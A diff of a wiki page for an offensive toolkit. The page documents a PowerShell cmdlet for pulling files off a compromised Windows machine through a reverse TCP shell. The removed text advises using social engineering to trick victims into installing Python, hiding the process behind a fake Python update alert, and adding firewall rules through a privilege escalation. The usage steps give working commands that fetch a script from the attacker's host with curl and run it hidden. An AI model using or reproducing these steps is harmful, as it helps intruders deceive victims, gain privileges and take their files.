@@ -14,39 +14,14 @@
    PS cmdlet Dev version: v1.3<br /><br />
 
 ## :octocat: Wiki Jump Links
-**[1] - [The Reason Why](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-the-reason-why)**<br />
-**[2] - [Cmdlet Description](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-cmdlet-description)**<br />
-**[3] - [Cmdlet Parameters](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-cmdlet-parameters)**<br />
-**[4] - [Remarks|Final Notes](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-remarksfinal-notes)**<br />
-**[5] - [Download Cmdlet](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-download-cmdlet)**<br />
-**[6] - [Get-Help Cmdlet](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-download-cmdlet)**<br />
-**[7] - [Report Issues](https://github.com/r00t-3xp10it/venom/issues)**<br /><br />
+**[1] - [Cmdlet Description](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-cmdlet-description)**<br />
+**[2] - [Cmdlet Parameters](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-cmdlet-parameters)**<br />
+**[3] - [Remarks|Final Notes](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-remarksfinal-notes)**<br />
+**[4] - [Download Cmdlet](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-download-cmdlet)**<br />
+**[5] - [Get-Help Cmdlet](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-download-cmdlet)**<br />
+**[6] - [Report Issues](https://github.com/r00t-3xp10it/venom/issues)**<br /><br />
 
 ---
-
-<br /><br />
-
-## :octocat: The Reason Why
-
-   [venom](https://github.com/r00t-3xp10it/venom) amsi evasion agents are reverse tcp shell's written in diferent languages ( **PS | Python | C-exe** ).<br />
-   Thats means attacker gets back a **'cmd prompt'** to interact with remote system. A fews days ago in a github<br />
-   conversation **`@europol`** have ask me how to download files from compromissed machine using shell access ?<br />
-   '*Because many of the native tools installed required some type of authentication or administrator privileges*' ..<br /><br />
-   **My response:** Use python http.server (userland) on target machine to build an webserver, and then access it on<br />
-   attacker web browser to be abble to read/download/browse directorys. **<= REMARK:** http.server its limited to<br />
-   what he can do derivated to remote dir **[`ACL permissions`](https://docs.microsoft.com/en-us/windows/win32/secauthz/access-control-lists)** (R)(W)(F) attributes. (depending of **shell** privileges)<br /><br />
-   **His response:** *And if target machine does not have python (http.server) installed ??*<br /><br />
-   **My response:** Use [Social Engineering](https://www.webroot.com/us/en/resources/tips-articles/what-is-social-engineering) technic to trick target user into installing python..<br />
-
-![hui](https://user-images.githubusercontent.com/23490060/98138211-c56df480-1eba-11eb-886b-4e068f9ed857.png)<br />
-
-**Final Notes:** **[`webserver.ps1`](https://github.com/r00t-3xp10it/venom/blob/master/aux/webserver.ps1)** **IF** executed through **`powershell -WindowStyle Hidden`** parameter then it will execute in an hidden terminal, and the only thing target user see's its the MsgBox Alerting for one python security update available (pending) and the python windows installer spawning from time to time ([<**-SForce**>][<**-STime**>] configurated loops). **IF** target system has python installed then webserver only executes the server silent without any interaction with target or any terminal popup's 
-
-If executed with administrator privileges then this cmdlet **add's one firewall rule to allow server silent connections**<br />IF the shell does not have admin privileges, then 'ComputerDefaults.exe' **EOP** will be used to create the firewall rule<br />If you wish to manual delete the firewall rule: `netsh advfirewall firewall delete rule name="python.exe"` (admin)
-
-![add](https://user-images.githubusercontent.com/23490060/99463832-8a45d980-292e-11eb-8c82-53d65d06197c.png)
-
-**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-synopsis)**<br />
 
 <br /><br />
 
@@ -56,17 +31,17 @@ If executed with administrator privileges then this cmdlet **add's one firewall 
 
    1º - Place this cmdlet in attacker machine [apache2](https://httpd.apache.org/) webroot (bash prompt)<br />
 
-        cp venom/aux/webserver.ps1 /var/www/html/webserver.ps1
+        cp venom/aux/Sherlock.ps1 /var/www/html/Sherlock.ps1
 
    2º - Then upload the webserver using the reverse tcp shell prompt<br />
 
-        cmd /c curl http://LHOST/webserver.ps1 -o %tmp%\webserver.ps1
+        cmd /c curl http://LHOST/Sherlock.ps1 -o %tmp%\Sherlock.ps1
 
    3º - Now remote execute webserver using the reverse tcp shell prompt<br />
 
-        powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -SEnum Verbose
+        powershell -W 1 Import-Module -Name "$Env:TMP\Sherlock.ps1" -Force;Find-AllVulns
 
-   4º - In attacker PC access **`'http://RHOST:8086/'`** (web browser) to read/browse/download files.<br />
+<br />
 
 ![ijk](https://user-images.githubusercontent.com/23490060/98397228-ef5c1e00-2056-11eb-80b8-440fea0f8660.png)<br /><br />
 
